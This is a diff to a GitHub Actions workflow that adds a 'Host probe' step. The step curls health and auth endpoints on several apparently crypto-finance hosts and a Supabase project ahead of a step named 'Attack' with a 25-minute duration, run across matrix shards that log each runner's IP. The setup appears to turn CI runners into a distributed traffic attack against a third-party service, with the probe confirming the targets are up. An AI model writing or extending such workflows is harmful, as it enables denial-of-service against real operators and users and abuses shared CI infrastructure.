@@ -22,6 +22,8 @@ jobs:
           node-version: 20
       - name: Runner info
         run: echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
+      - name: Host probe
+        run: for u in https://api.bitfifinance.com/health https://bitfi-api.onrender.com/health https://api.bitfi.finance/health https://uultqefwalhxvmcyzihl.supabase.co/auth/v1/settings; do echo -n "$u => "; curl -sS -m 10 -o /dev/null -w '%{http_code} %{time_total} %{redirect_url}\n' "$u" || true; done
       - name: Attack
         env:
           DURATION_MS: "1500000"
